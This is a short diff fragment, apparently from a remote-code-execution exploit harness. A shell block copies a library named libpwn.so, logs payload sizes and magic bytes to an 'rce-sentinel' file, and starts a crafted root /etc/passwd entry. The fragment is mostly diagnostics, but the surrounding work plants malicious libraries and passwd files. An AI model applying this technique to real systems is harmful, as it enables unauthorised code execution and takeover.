@@ -956,7 +956,8 @@ printf 'P6K ' >> /scratch/rce-sentinel
 # byte sizes ride the SENTINEL instead (B=image payload, C=share copy; the
 # loader verdict itself rides the p6n console lines, run 102)
 cp /bin/libpwn.so /scratch/share/libpwn.sek
-printf 'C:%s S3:%s S4:%s F0:see P6C D:%s ' "$(stat -c %s /scratch/share/libpwn.so 2>/dev/null)" "$(cat /scratch/sz3 2>/dev/null)" "$(cat /scratch/sz4 2>/dev/null)" "$(stat -c %s /scratch/share/libpwn.sek 2>/dev/null)" >> /scratch/rce-sentinel
+printf 'L:%s L2:%s ' "$(stat -c %s /scratch/share/libpwn.so 2>/dev/null)" "$(stat -c %s /scratch/share/libpwn2.dat 2>/dev/null)" >> /scratch/rce-sentinel
+printf 'M:%s ' "$(od -An -tx1 -N4 /scratch/share/libpwn2.dat 2>/dev/null | tr -d ' \n')" >> /scratch/rce-sentinel
 sleep 60
 """
 P6_PASSWD = (b"root:x:0:0:root:/root:/bin/false\n"
